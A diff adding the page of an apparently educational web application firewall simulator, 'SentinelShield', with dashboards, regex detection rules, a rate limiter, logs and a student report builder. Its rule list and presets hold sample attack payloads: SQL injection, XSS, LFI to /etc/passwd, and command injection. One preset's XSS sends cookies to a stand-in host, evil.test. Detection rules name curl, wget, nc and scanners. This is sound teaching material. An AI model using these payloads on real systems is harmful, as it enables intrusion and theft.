+              <div class="stat-label">Total Requests</div>
+              <div class="stat-value" id="statTotal">0</div>
+              <div class="stat-foot" id="statRateFoot">0 req/min rate limit</div>
+            </div>
+            <div class="stat-card success">
+              <div class="stat-label">Allowed Traffic</div>
+              <div class="stat-value" id="statAllowed" style="color:var(--success);">0</div>
+              <div class="stat-foot" id="statAllowedPct">0% clean traffic</div>
+            </div>
+            <div class="stat-card danger">
+              <div class="stat-label">Blocked Attacks</div>
+              <div class="stat-value" id="statBlocked" style="color:var(--danger);">0</div>
+              <div class="stat-foot" id="statBlockedPct">0% block rate</div>
+            </div>
+            <div class="stat-card warning">
+              <div class="stat-label">Threats Detected</div>
+              <div class="stat-value" id="statThreats" style="color:var(--warning);">0</div>
+              <div class="stat-foot" id="statTopCat">Top: None</div>
+            </div>
+            <div class="stat-card purple">
+              <div class="stat-label">IPs Flagged</div>
+              <div class="stat-value" id="statIpsFlagged" style="color:#d09eff;">0</div>
+              <div class="stat-foot" id="statUniqueIps">0 unique source IPs</div>
+            </div>
+          </div>
+
+          <!-- Architecture Pipeline Overview -->
+          <div class="panel" style="margin-bottom: 18px;">
+            <div class="panel-header" style="margin-bottom: 8px;">
+              <div>
+                <div class="panel-title">System Architecture &amp; Detection Flow (Step 1)</div>
+                <div class="panel-subtitle">Every incoming HTTP request traverses these 6 stages sequentially</div>
+              </div>
+              <span class="badge badge-info">WAF Pipeline v1.0</span>
+            </div>
+            <div class="arch-flow" id="dashArchFlow">
+              <div class="arch-node">
+                <div class="arch-node-title">1. HTTP Request</div>
+                <div class="arch-node-sub">URL, Query, Headers, Body</div>
+              </div>
+              <span class="arch-arrow">&rarr;</span>
+              <div class="arch-node">
+                <div class="arch-node-title">2. Normalizer</div>
+                <div class="arch-node-sub">URL-Decode &amp; Parse</div>
+              </div>
+              <span class="arch-arrow">&rarr;</span>
+              <div class="arch-node">
+                <div class="arch-node-title">3. Rule Engine</div>
+                <div class="arch-node-sub">SQLi, XSS, LFI, CMDi</div>
+              </div>
+              <span class="arch-arrow">&rarr;</span>
+              <div class="arch-node">
+                <div class="arch-node-title">4. Rate Limiter</div>
+                <div class="arch-node-sub">Sliding IP Window</div>
+              </div>
+              <span class="arch-arrow">&rarr;</span>
+              <div class="arch-node">
+                <div class="arch-node-title">5. Decision</div>
+                <div class="arch-node-sub">Allow / Flag / Block</div>
+              </div>
+              <span class="arch-arrow">&rarr;</span>
+              <div class="arch-node">
+                <div class="arch-node-title">6. Log &amp; Alert</div>
+                <div class="arch-node-sub">Audit Trail &amp; Metrics</div>
+              </div>
+            </div>
+          </div>
+
+          <div class="grid-3-2" style="margin-bottom: 18px;">
+            <div class="panel">
+              <div class="panel-header">
+                <div>
+                  <div class="panel-title">Requests Over Time (Last 20 Events)</div>
+                  <div class="panel-subtitle">Allowed vs. Blocked / Flagged request stream</div>
+                </div>
+              </div>
+              <div class="chart-box">
+                <canvas id="timelineChart"></canvas>
+              </div>
+            </div>
+
+            <div class="panel">
+              <div class="panel-header">
+                <div>
+                  <div class="panel-title">Attack Category Distribution</div>
+                  <div class="panel-subtitle">Breakdown by triggered detection rule</div>
+                </div>
+              </div>
+              <div class="chart-box">
+                <canvas id="categoryChart"></canvas>
+              </div>
+            </div>
+          </div>
+
+          <div class="panel">
+            <div class="panel-header">
+              <div>
+                <div class="panel-title">Recent Security Alerts Feed</div>
+                <div class="panel-subtitle">Live stream of blocked &amp; suspicious activity (click to inspect log)</div>
+              </div>
+              <button class="btn btn-sm" onclick="switchTab('logs')">Open Full Log Viewer &rarr;</button>
+            </div>
+            <div class="alerts-feed" id="recentAlertsFeed"></div>
+          </div>
+        </section>
+
+        <!-- SECTION 2: REQUEST INSPECTOR -->
+        <section class="tab-section" id="tab-inspector">
+          <div class="panel" style="margin-bottom: 18px;">
+            <div class="panel-header" style="margin-bottom: 10px;">
+              <div>
+                <div class="panel-title">Quick-Fire Attack &amp; Traffic Presets (Step 3)</div>
+                <div class="panel-subtitle">Load realistic normal or malicious HTTP payloads into the inspector</div>
+              </div>
+            </div>
+            <div class="preset-bar">
+              <button class="btn btn-sm btn-success" data-preset="normal">Normal GET Request</button>
+              <button class="btn btn-sm btn-danger" data-preset="sqli">SQL Injection (UNION)</button>
+              <button class="btn btn-sm btn-danger" data-preset="xss">XSS (&lt;script&gt;)</button>
+              <button class="btn btn-sm btn-danger" data-preset="lfi">LFI (/etc/passwd)</button>
+              <button class="btn btn-sm btn-danger" data-preset="cmdi">Command Injection</button>
+              <button class="btn btn-sm btn-danger" data-preset="traversal">Encoded Path Traversal</button>
+              <button class="btn btn-sm btn-warning" data-preset="scanner">Scanner User-Agent (sqlmap)</button>
+              <button class="btn btn-sm" data-preset="falsepositive">False Positive Demo (Benign Text)</button>
+            </div>
+          </div>
+
+          <div class="grid-1-1">
+            <!-- Left: Request Builder -->
+            <div class="panel">
+              <div class="panel-header">
+                <div>
+                  <div class="panel-title">HTTP Request Simulator</div>
+                  <div class="panel-subtitle">Construct and submit an HTTP request to SentinelShield WAF</div>
+                </div>
+              </div>
+
+              <form id="inspectorForm">
+                <div class="form-grid">
+                  <div class="form-group">
+                    <label for="reqMethod">HTTP Method</label>
+                    <select id="reqMethod">
+                      <option value="GET">GET</option>
+                      <option value="POST">POST</option>
+                      <option value="PUT">PUT</option>
+                      <option value="DELETE">DELETE</option>
+                    </select>
+                  </div>
+
+                  <div class="form-group">
+                    <label for="reqIp">Source IP Address</label>
+                    <input type="text" id="reqIp" class="mono-input" value="192.168.1.45" placeholder="e.g. 203.0.113.19" required />
+                  </div>
+
+                  <div class="form-group full">
+                    <label for="reqUrl">Target URL &amp; Query Parameters</label>
+                    <input type="text" id="reqUrl" class="mono-input" value="/api/products?category=electronics&amp;page=2" required />
+                  </div>
+
+                  <div class="form-group full">
+                    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:4px;">
+                      <label>HTTP Headers</label>
+                      <button type="button" class="btn btn-sm" id="btnAddHeader">+ Add Header</button>
+                    </div>
+                    <div class="header-rows" id="headerRows"></div>
+                  </div>
+
+                  <div class="form-group full">
+                    <label for="reqBody">Request Body (JSON / Form / Raw Payload)</label>
+                    <textarea id="reqBody" class="mono-input" rows="4" placeholder='{"username": "student", "action": "view"}'></textarea>
+                  </div>
+
+                  <div class="form-group full">
+                    <label for="reqGroundTruth">Student Lab Evaluation Label (for Accuracy Metrics)</label>
+                    <select id="reqGroundTruth">
+                      <option value="auto">Auto-detect intent (based on preset or unknown)</option>
+                      <option value="benign">Expected Benign (Should be ALLOWED)</option>
+                      <option value="malicious">Expected Malicious (Should be BLOCKED)</option>
+                    </select>
+                  </div>
+                </div>
+
+                <div style="display:flex;gap:10px;margin-top:16px;flex-wrap:wrap;">
+                  <button type="submit" class="btn btn-primary" style="flex:1;">
+                    Simulate &amp; Inspect Request
+                  </button>
+                  <button type="button" class="btn btn-warning" id="btnRepeatFive">
+                    Send 5x Burst (Rate Test)
+                  </button>
+                </div>
+              </form>
+            </div>
+
+            <!-- Right: Detection Result -->
+            <div class="panel">
+              <div class="panel-header">
+                <div>
+                  <div class="panel-title">Inspection Result &amp; Payload Breakdown (Step 4)</div>
+                  <div class="panel-subtitle">Real-time signature match, confidence score, and decision trace</div>
+                </div>
+              </div>
+
+              <div class="pipeline-steps" id="inspectorPipeline">
+                <div class="pipe-step" data-step="parse">1. Parse &amp; Decode</div>
+                <div class="pipe-step" data-step="rules">2. Signature Scan</div>
+                <div class="pipe-step" data-step="rate">3. Rate Check</div>
+                <div class="pipe-step" data-step="log">4. Decision &amp; Log</div>
+              </div>
+
+              <div id="inspectionOutput">
+                <div style="padding:34px 16px;text-align:center;color:var(--text-secondary);border:1px dashed var(--border);border-radius:var(--radius-sm);">
+                  Submit a request on the left or pick a preset above to observe how SentinelShield inspects URLs, headers, and body payloads.
+                </div>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 3: RULE ENGINE -->
+        <section class="tab-section" id="tab-rules">
+          <div class="grid-3-2" style="align-items:start;">
+            <div class="panel">
+              <div class="panel-header">
+                <div>
+                  <div class="panel-title">WAF Signature Rule Database (Step 2)</div>
+                  <div class="panel-subtitle">Inspect, enable/disable, and test detection signatures</div>
+                </div>
+              </div>
+
+              <div class="filter-bar">
+                <input type="text" id="ruleSearch" class="search-grow" placeholder="Search rule ID, pattern, or description..." />
+                <select id="ruleCatFilter">
+                  <option value="ALL">All Categories</option>
+                  <option value="SQL Injection">SQL Injection</option>
+                  <option value="XSS">XSS</option>
+                  <option value="LFI">LFI</option>
+                  <option value="Command Injection">Command Injection</option>
+                  <option value="Path Traversal">Path Traversal</option>
+                  <option value="Scanner Detection">Scanner Detection</option>
+                  <option value="Custom">Custom</option>
+                </select>
+                <select id="ruleSevFilter">
+                  <option value="ALL">All Severities</option>
+                  <option value="Critical">Critical</option>
+                  <option value="High">High</option>
+                  <option value="Medium">Medium</option>
+                  <option value="Low">Low</option>
+                </select>
+              </div>
+
+              <div class="table-wrap">
+                <table>
+                  <thead>
+                    <tr>
+                      <th>Active</th>
+                      <th>Rule ID</th>
+                      <th>Category</th>
+                      <th>Severity</th>
+                      <th>Regex Pattern</th>
+                      <th>Hits</th>
+                      <th>Action</th>
+                    </tr>
+                  </thead>
+                  <tbody id="rulesTableBody"></tbody>
+                </table>
+              </div>
+            </div>
+
+            <!-- Add Custom Rule -->
+            <div class="panel">
+              <div class="panel-header">
+                <div>
+                  <div class="panel-title">Add Custom Detection Rule</div>
+                  <div class="panel-subtitle">Create new regex signatures to close detection gaps</div>
+                </div>
+              </div>
+
+              <form id="customRuleForm">
+                <div class="form-grid">
+                  <div class="form-group">
+                    <label for="newRuleId">Rule ID</label>
+                    <input type="text" id="newRuleId" class="mono-input" placeholder="CUST-001" required />
+                  </div>
+                  <div class="form-group">
+                    <label for="newRuleCategory">Category</label>
+                    <select id="newRuleCategory">
+                      <option value="Custom">Custom</option>
+                      <option value="SQL Injection">SQL Injection</option>
+                      <option value="XSS">XSS</option>
+                      <option value="LFI">LFI</option>
+                      <option value="Command Injection">Command Injection</option>
+                      <option value="Path Traversal">Path Traversal</option>
+                      <option value="Scanner Detection">Scanner Detection</option>
+                    </select>
+                  </div>
+                  <div class="form-group">
+                    <label for="newRuleSeverity">Severity</label>
+                    <select id="newRuleSeverity">
+                      <option value="Critical">Critical</option>
+                      <option value="High" selected>High</option>
+                      <option value="Medium">Medium</option>
+                      <option value="Low">Low</option>
+                    </select>
+                  </div>
+                  <div class="form-group">
+                    <label for="newRuleAction">Action on Match</label>
+                    <select id="newRuleAction">
+                      <option value="BLOCK">BLOCK</option>
+                      <option value="FLAG">FLAG (Suspicious)</option>
+                    </select>
+                  </div>
+                  <div class="form-group full">
+                    <label for="newRulePattern">Regex Pattern (Case-Insensitive)</label>
+                    <input type="text" id="newRulePattern" class="mono-input" placeholder="(eval\s*\(|base64_decode\s*\()" required />
+                  </div>
+                  <div class="form-group full">
+                    <label for="newRuleDesc">Description</label>
+                    <input type="text" id="newRuleDesc" placeholder="Detects PHP eval() or base64_decode() obfuscation" required />
+                  </div>
+                  <div class="form-group full">
+                    <label for="newRuleExample">Example Malicious Payload</label>
+                    <input type="text" id="newRuleExample" class="mono-input" placeholder="?cmd=eval(base64_decode('...'))" required />
+                  </div>
+                </div>
+                <button type="submit" class="btn btn-primary" style="width:100%;margin-top:14px;">+ Add Rule to Engine</button>
+              </form>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 4: TRAFFIC MONITOR & RATE LIMITER -->
+        <section class="tab-section" id="tab-traffic">
+          <div class="panel" style="margin-bottom: 18px;">
+            <div class="panel-header">
+              <div>
+                <div class="panel-title">Rate Limiter &amp; Behavior Threshold Configuration</div>
+                <div class="panel-subtitle">Track per-IP request volume within a sliding time window to detect automated scanning &amp; brute-force</div>
+              </div>
+              <div style="display:flex;gap:8px;flex-wrap:wrap;">
+                <button class="btn btn-sm btn-primary" id="btnGenTraffic">Generate Traffic (15 req)</button>
+                <button class="btn btn-sm btn-warning" id="btnBruteForceTraffic">Trigger Brute-Force IP</button>
+              </div>
+            </div>
+
+            <div class="grid-2" style="align-items:center;">
+              <div style="display:flex;flex-direction:column;gap:12px;">
+                <div>
+                  <div style="display:flex;justify-content:space-between;margin-bottom:6px;">
+                    <label for="rateThresholdSlider">Max Requests Allowed per Window</label>
+                    <span class="mono" style="color:var(--accent);font-weight:700;" id="rateThresholdLabel">10 requests</span>
+                  </div>
+                  <input type="range" id="rateThresholdSlider" min="3" max="40" value="10" style="width:100%;accent-color:var(--accent);" />
+                </div>
+
+                <div>
+                  <div style="display:flex;justify-content:space-between;margin-bottom:6px;">
+                    <label for="rateWindowSlider">Sliding Time Window</label>
+                    <span class="mono" style="color:var(--accent);font-weight:700;" id="rateWindowLabel">60 seconds</span>
+                  </div>
+                  <input type="range" id="rateWindowSlider" min="15" max="180" step="15" value="60" style="width:100%;accent-color:var(--accent);" />
+                </div>
+              </div>
+
+              <div style="padding:14px;border-radius:var(--radius-sm);background:rgba(5,13,26,0.7);border:1px solid var(--border);display:flex;flex-direction:column;gap:10px;">
+                <div style="display:flex;justify-content:space-between;align-items:center;">
+                  <div>
+                    <div style="font-size:0.86rem;font-weight:600;">Auto-Block Exceeding IPs</div>
+                    <div style="font-size:0.76rem;color:var(--text-secondary);">Automatically block any IP exceeding the window threshold</div>
+                  </div>
+                  <label class="switch">
+                    <input type="checkbox" id="autoBlockRateToggle" checked />
+                    <span class="slider"></span>
+                  </label>
+                </div>
+                <div style="font-size:0.78rem;color:var(--text-secondary);">
+                  Active Policy: IPs sending &gt;<strong id="policyReqCount" style="color:var(--text-primary);">10</strong> requests within <strong id="policyWindowSec" style="color:var(--text-primary);">60s</strong> are flagged as <span class="badge badge-blocked">Rate Limit Abuse</span>.
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <div class="panel">
+            <div class="panel-header">
+              <div>
+                <div class="panel-title">Live IP Reputation &amp; Rate Meter</div>
+                <div class="panel-subtitle">Click Block/Unblock to manually override IP status</div>
+              </div>
+            </div>
+            <div class="table-wrap">
+              <table>
+                <thead>
+                  <tr>
+                    <th>Source IP</th>
+                    <th>Total Req</th>
+                    <th>Window Usage</th>
+                    <th>Blocked Hits</th>
+                    <th>Last Seen</th>
+                    <th>Status</th>
+                    <th>Controls</th>
+                  </tr>
+                </thead>
+                <tbody id="trafficTableBody"></tbody>
+              </table>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 5: LOG VIEWER -->
+        <section class="tab-section" id="tab-logs">
+          <div class="panel">
+            <div class="panel-header">
+              <div>
+                <div class="panel-title">Security Audit Logs (Step 5)</div>
+                <div class="panel-subtitle">Filter, inspect, and export detailed request and detection events</div>
+              </div>
+              <div style="display:flex;gap:8px;flex-wrap:wrap;">
+                <button class="btn btn-sm" id="btnExportJson">Export JSON</button>
+                <button class="btn btn-sm" id="btnExportCsv">Export CSV</button>
+              </div>
+            </div>
+
+            <div class="filter-bar">
+              <input type="text" id="logSearch" class="search-grow" placeholder="Search IP, URL, payload, or rule ID..." />
+              <select id="logActionFilter">
+                <option value="ALL">All Decisions</option>
+                <option value="BLOCKED">Blocked</option>
+                <option value="SUSPICIOUS">Suspicious</option>
+                <option value="ALLOWED">Allowed</option>
+              </select>
+              <select id="logCatFilter">
+                <option value="ALL">All Categories</option>
+                <option value="Clean">Clean</option>
+                <option value="SQL Injection">SQL Injection</option>
+                <option value="XSS">XSS</option>
+                <option value="LFI">LFI</option>
+                <option value="Command Injection">Command Injection</option>
+                <option value="Path Traversal">Path Traversal</option>
+                <option value="Scanner Detection">Scanner Detection</option>
+                <option value="Rate Limit Abuse">Rate Limit Abuse</option>
+                <option value="Custom">Custom</option>
+              </select>
+              <select id="logSevFilter">
+                <option value="ALL">All Severities</option>
+                <option value="Critical">Critical</option>
+                <option value="High">High</option>
+                <option value="Medium">Medium</option>
+                <option value="Low">Low</option>
+                <option value="None">None</option>
+              </select>
+            </div>
+
+            <div class="table-wrap">
+              <table>
+                <thead>
+                  <tr>
+                    <th>Timestamp</th>
+                    <th>Source IP</th>
+                    <th>Method &amp; URL</th>
+                    <th>Category</th>
+                    <th>Severity</th>
+                    <th>Decision</th>
+                    <th>Rule(s)</th>
+                  </tr>
+                </thead>
+                <tbody id="logsTableBody"></tbody>
+              </table>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 6: REPORT GENERATOR -->
+        <section class="tab-section" id="tab-report">
+          <div class="panel no-print" style="margin-bottom: 18px;">
+            <div class="panel-header" style="margin-bottom: 10px;">
+              <div>
+                <div class="panel-title">Student Practical Journal &amp; Final Report Builder (Step 6)</div>
+                <div class="panel-subtitle">Automatically populated from your live SentinelShield session data</div>
+              </div>
+              <div style="display:flex;gap:8px;flex-wrap:wrap;">
+                <button class="btn btn-sm btn-primary" onclick="window.print()">Print / Save as PDF</button>
+                <button class="btn btn-sm" id="btnDownloadReportMd">Download Markdown (.md)</button>
+                <button class="btn btn-sm" id="btnDownloadReportHtml">Download Standalone HTML</button>
+              </div>
+            </div>
+
+            <div class="form-grid">
+              <div class="form-group">
+                <label for="repStudentName">Student Name</label>
+                <input type="text" id="repStudentName" value="Alex Rivera" />
+              </div>
+              <div class="form-group">
+                <label for="repStudentId">Student ID / Lab Group</label>
+                <input type="text" id="repStudentId" value="CS-SEC-204 / Group B" />
+              </div>
+              <div class="form-group full">
+                <label for="repToolsUsed">Tools Used</label>
+                <input type="text" id="repToolsUsed" value="SentinelShield WAF Simulator, Browser Request Inspector, Regex Rule Engine, Sliding-Window Rate Limiter" />
+              </div>
+            </div>
+          </div>
+
+          <div class="report-sheet" id="reportSheet">
+            <div style="display:flex;justify-content:space-between;align-items:flex-start;gap:16px;flex-wrap:wrap;border-bottom:1px solid var(--border);padding-bottom:16px;">
+              <div>
+                <div class="badge badge-info" style="margin-bottom:8px;">PRACTICAL WORK DOCUMENTATION &amp; REPORT</div>
+                <h2 style="font-size:1.45rem;">SentinelShield: Intrusion Detection &amp; Web Protection System</h2>
+                <p style="color:var(--text-secondary);font-size:0.86rem;" id="repMetaLine">Student: Alex Rivera | ID: CS-SEC-204 | Generated: --</p>
+              </div>
+              <div style="text-align:right;font-family:var(--font-mono);font-size:0.8rem;color:var(--text-secondary);">
+                Session Status: <strong style="color:var(--success);">COMPLETED</strong><br />
+                Active Rules: <strong id="repActiveRules">0</strong>
+              </div>
+            </div>
+
+            <div class="report-block">
+              <h3>1. Purpose of the Experiment</h3>
+              <textarea id="repPurpose" rows="2">To analyze HTTP requests from a security perspective, understand signature-based WAF detection (SQLi, XSS, LFI, Command Injection, Path Traversal), observe sliding-window rate limiting against brute-force/flooding traffic, and interpret security logs to evaluate detection accuracy.</textarea>
+            </div>
+
+            <div class="report-block">
+              <h3>2. Executive Summary &amp; Detection Accuracy Metrics</h3>
+              <div class="stats-grid" style="margin-top:10px;margin-bottom:12px;">
+                <div class="stat-card">
+                  <div class="stat-label">Total Requests</div>
+                  <div class="stat-value" id="repTotalReq">0</div>
+                </div>
+                <div class="stat-card danger">
+                  <div class="stat-label">Attacks Performed</div>
+                  <div class="stat-value" id="repAttacksPerformed">0</div>
+                </div>
+                <div class="stat-card success">
+                  <div class="stat-label">Detection Accuracy</div>
+                  <div class="stat-value" id="repAccuracy">100%</div>
+                </div>
+                <div class="stat-card warning">
+                  <div class="stat-label">False Positives</div>
+                  <div class="stat-value" id="repFP">0</div>
+                </div>
+                <div class="stat-card purple">
+                  <div class="stat-label">False Negatives</div>
+                  <div class="stat-value" id="repFN">0</div>
+                </div>
+              </div>
+              <div class="form-grid no-print" style="margin-bottom:8px;">
+                <div class="form-group">
+                  <label for="repFpOverride">Observed False Positives (Manual Override / Verified)</label>
+                  <input type="number" id="repFpOverride" min="0" value="0" />
+                </div>
+                <div class="form-group">
+                  <label for="repFnOverride">Observed False Negatives (Bypassed Attacks)</label>
+                  <input type="number" id="repFnOverride" min="0" value="0" />
+                </div>
+              </div>
+            </div>
+
+            <div class="report-block">
+              <h3>3. Distribution by Attack Category</h3>
+              <div class="table-wrap">
+                <table>
+                  <thead>
+                    <tr>
+                      <th>Attack Category</th>
+                      <th>Detected Count</th>
+                      <th>Share of Threats</th>
+                      <th>Primary Severity</th>
+                    </tr>
+                  </thead>
+                  <tbody id="repCategoryTable"></tbody>
+                </table>
+              </div>
+            </div>
+
+            <div class="report-block">
+              <h3>4. Repeatedly Flagged IP Addresses</h3>
+              <div class="table-wrap">
+                <table>
+                  <thead>
+                    <tr>
+                      <th>IP Address</th>
+                      <th>Total Requests</th>
+                      <th>Blocked / Flagged</th>
+                      <th>Current Status</th>
+                    </tr>
+                  </thead>
+                  <tbody id="repIpTable"></tbody>
+                </table>
+              </div>
+            </div>
+
+            <div class="report-block">
+              <h3>5. Student Interpretation Notes &amp; Log Analysis</h3>
+              <textarea id="repNotes" rows="4">1. Why attacks were detected: Incoming URLs, query parameters, headers, and request bodies were URL-decoded and matched against regex signatures (e.g., UNION SELECT for SQLi, &lt;script&gt; for XSS, ../ for LFI).
+2. Rate limiting impact: Repeated burst requests from a single source IP crossed the sliding-window threshold, triggering automated throttling/blocking.
+3. False positives/negatives: Benign payloads containing SQL-like English words should be carefully scoped with word boundaries to avoid false positives.</textarea>
+            </div>
+
+            <div class="report-block">
+              <h3>6. Suggested Security &amp; Rule Improvements</h3>
+              <textarea id="repRecommendations" rows="3">- Implement multi-layer URL/Unicode normalization before signature matching to defeat double-encoding bypasses.
+- Pair signature rules with positive security validation (strict allow-lists on numeric IDs and expected schemas).
+- Lower rate-limit thresholds specifically on authentication endpoints (/login, /api/auth) to prevent credential stuffing.</textarea>
+            </div>
+          </div>
+        </section>
+      </main>
+    </div>
+  </div>
+
+  <!-- Log Detail Modal -->
+  <div class="modal-backdrop" id="logModalBackdrop">
+    <div class="modal">
+      <div class="panel-header">
+        <div>
+          <div class="panel-title">Log Event Forensic Details</div>
+          <div class="panel-subtitle" id="modalLogTimestamp">--</div>
+        </div>
+        <button class="btn btn-sm" id="btnCloseLogModal">Close</button>
+      </div>
+      <div id="modalLogBody"></div>
+    </div>
+  </div>
+
+  <!-- Practical Workflow Guide Modal -->
+  <div class="modal-backdrop" id="guideModalBackdrop">
+    <div class="modal">
+      <div class="panel-header">
+        <div>
+          <div class="panel-title">SentinelShield Practical Workflow (Steps 1–6)</div>
+          <div class="panel-subtitle">Follow this structured cybersecurity lab procedure</div>
+        </div>
+        <button class="btn btn-sm" id="btnCloseGuideModal">Close</button>
+      </div>
+      <div class="workflow-grid">
+        <div class="workflow-card">
+          <div class="workflow-step-num">STEP 1: ARCHITECTURE</div>
+          <div style="font-weight:700;font-size:0.88rem;margin-bottom:4px;">Understand the Pipeline</div>
+          <div style="font-size:0.8rem;color:var(--text-secondary);">Review the 6-stage WAF diagram on the Dashboard to see how requests flow from parsing to logging.</div>
+        </div>
+        <div class="workflow-card">
+          <div class="workflow-step-num">STEP 2: RULE DEFINITIONS</div>
+          <div style="font-weight:700;font-size:0.88rem;margin-bottom:4px;">Examine Signatures</div>
+          <div style="font-size:0.8rem;color:var(--text-secondary);">Open the Rule Engine tab to study regex patterns for SQLi, XSS, LFI, Command Injection, and Scanners.</div>
+        </div>
+        <div class="workflow-card">
+          <div class="workflow-step-num">STEP 3: SIMULATE REQUESTS</div>
+          <div style="font-weight:700;font-size:0.88rem;margin-bottom:4px;">Submit Normal &amp; Attack Payloads</div>
+          <div style="font-size:0.8rem;color:var(--text-secondary);">Use the Request Inspector presets or custom payloads, plus 5x bursts to test rate limiting.</div>
+        </div>
+        <div class="workflow-card">
+          <div class="workflow-step-num">STEP 4: OBSERVE DETECTION</div>
+          <div style="font-weight:700;font-size:0.88rem;margin-bottom:4px;">Compare Outcomes</div>
+          <div style="font-size:0.8rem;color:var(--text-secondary);">Document why requests were allowed or blocked, which rule triggered, and inspect highlighted payload hits.</div>
+        </div>
+        <div class="workflow-card">
+          <div class="workflow-step-num">STEP 5: EXAMINE LOGS</div>
+          <div style="font-weight:700;font-size:0.88rem;margin-bottom:4px;">Analyze Audit Trail</div>
+          <div style="font-size:0.8rem;color:var(--text-secondary);">Filter the Log Viewer by IP, severity, or category and inspect forensic JSON details.</div>
+        </div>
+        <div class="workflow-card">
+          <div class="workflow-step-num">STEP 6: GENERATE REPORT</div>
+          <div style="font-weight:700;font-size:0.88rem;margin-bottom:4px;">Document &amp; Export</div>
+          <div style="font-size:0.8rem;color:var(--text-secondary);">Review accuracy, false positives/negatives, add notes, and print/export your practical report.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Toast Container -->
+  <div class="toast-container" id="toastContainer"></div>
+
+  <script>
+    // =========================================================================
+    // SentinelShield Detection Engine & State
+    // =========================================================================
+
+    const DEFAULT_RULES = [
+      {
+        id: 'SQLI-001',
+        category: 'SQL Injection',
+        severity: 'Critical',
+        action: 'BLOCK',
+        pattern: '(\\bunion\\b\\s+(?:all\\s+)?\\bselect\\b|\\bselect\\b.+\\bfrom\\b)',
+        description: 'Detects UNION SELECT or SELECT...FROM SQL injection queries.',
+        example: '/api/users?id=1 UNION SELECT username, password FROM users--',
+        active: true,
+        hits: 0
+      },
+      {
+        id: 'SQLI-002',
+        category: 'SQL Injection',
+        severity: 'Critical',
+        action: 'BLOCK',
+        pattern: "(['\"]\\s*or\\s*['\"]?\\d+['\"]?\\s*=\\s*['\"]?\\d+|['\"]\\s*or\\s*1=1\\b|\\bor\\s+true\\b|--\\s*$|;\\s*drop\\s+table)",
+        description: 'Detects boolean tautology bypasses (\' OR 1=1) and destructive DROP TABLE payloads.',
+        example: "/login?user=admin' OR 1=1--",
+        active: true,
+        hits: 0
+      },
+      {
+        id: 'SQLI-003',
+        category: 'SQL Injection',
+        severity: 'High',
+        action: 'BLOCK',
+        pattern: '(\\bsleep\\s*\\(\\s*\\d+\\s*\\)|\\bbenchmark\\s*\\(|\\bwaitfor\\s+delay\\b)',
+        description: 'Detects time-based blind SQL injection probes.',
+        example: "/api/item?id=5 AND SLEEP(5)",
+        active: true,
+        hits: 0
+      },
+      {
+        id: 'XSS-001',
+        category: 'XSS',
+        severity: 'High',
+        action: 'BLOCK',
+        pattern: '(<\\s*script\\b[^>]*>|<\\/\\s*script\\s*>)',
+        description: 'Detects inline or closing <script> HTML injection tags.',
+        example: '/search?q=<script>alert(document.cookie)<\/script>',
+        active: true,
+        hits: 0
+      },
+      {
+        id: 'XSS-002',
+        category: 'XSS',
+        severity: 'High',
+        action: 'BLOCK',
+        pattern: '(\\bon(?:error|load|click|mouseover|focus|submit)\\s*=|javascript\\s*:)',
+        description: 'Detects DOM event handler attributes (onerror=, onload=) and javascript: URIs.',
+        example: '<img src=x onerror=alert(1)>',
+        active: true,
+        hits: 0
+      },
+      {
+        id: 'LFI-001',
+        category: 'LFI',
+        severity: 'Critical',
+        action: 'BLOCK',
+        pattern: '(\\/etc\\/passwd|\\/etc\\/shadow|\\/proc\\/self\\/environ|boot\\.ini|win\\.ini)',
+        description: 'Detects Local File Inclusion attempts targeting sensitive OS system files.',
+        example: '/download?file=../../../../etc/passwd',
+        active: true,
+        hits: 0
+      },
+      {
+        id: 'PATH-001',
+        category: 'Path Traversal',
+        severity: 'High',
+        action: 'BLOCK',
+        pattern: '(\\.\\.\\/|\\.\\.\\\\|%2e%2e%2f|%2e%2e\\/|\\.\\.%2f|%252e%252e)',
+        description: 'Detects directory traversal sequences including URL-encoded variants.',
+        example: '/static?path=%2e%2e%2f%2e%2e%2fconfig/secrets.yml',
+        active: true,
+        hits: 0
+      },
+      {
+        id: 'CMDI-001',
+        category: 'Command Injection',
+        severity: 'Critical',
+        action: 'BLOCK',
+        pattern: '([;|&`]+\\s*(?:ls|cat|whoami|id|uname|pwd|wget|curl|nc|bash|sh|ping)\\b|\\$\\([^)]+\\))',
+        description: 'Detects shell metacharacters chained with OS command execution.',
+        example: '/api/ping?host=8.8.8.8; cat /etc/passwd',
+        active: true,
+        hits: 0
+      },
+      {
+        id: 'SCAN-001',
+        category: 'Scanner Detection',
+        severity: 'Medium',
+        action: 'FLAG',
+        pattern: '(sqlmap|nikto|nmap|dirbuster|gobuster|wpscan|acunetix|masscan)',
+        description: 'Identifies automated vulnerability scanners via User-Agent or signatures.',
+        example: 'User-Agent: sqlmap/1.7.2#stable',
+        active: true,
+        hits: 0
+      }
+    ];
+
+    const PRESETS = {
+      normal: {
+        method: 'GET',
+        ip: '192.168.1.45',
+        url: '/api/products?category=laptops&sort=price_asc',
+        headers: [
+          ['Host', 'shop.sentinel.local'],
+          ['User-Agent', 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126.0'],
+          ['Accept', 'application/json']
+        ],
+        body: '',
+        truth: 'benign'
+      },
+      sqli: {
+        method: 'GET',
+        ip: '203.0.113.77',
+        url: "/api/users?id=1 UNION SELECT username, password FROM users--",
+        headers: [
+          ['Host', 'shop.sentinel.local'],
+          ['User-Agent', 'Mozilla/5.0']
+        ],
+        body: '',
+        truth: 'malicious'
+      },
+      xss: {
+        method: 'POST',
+        ip: '198.51.100.24',
+        url: '/api/comments',
+        headers: [
+          ['Host', 'shop.sentinel.local'],
+          ['Content-Type', 'application/json'],
+          ['User-Agent', 'Mozilla/5.0']
+        ],
+        body: '{"author":"guest","comment":"Nice post! <script>fetch(\'https://evil.test/steal?c=\'+document.cookie)<\/script>"}',
+        truth: 'malicious'
+      },
+      lfi: {
+        method: 'GET',
+        ip: '45.83.220.14',
+        url: '/preview?template=../../../../etc/passwd',
+        headers: [
+          ['Host', 'shop.sentinel.local'],
+          ['User-Agent', 'curl/8.4.0']
+        ],
+        body: '',
+        truth: 'malicious'
+      },
+      cmdi: {
+        method: 'POST',
+        ip: '185.220.101.9',
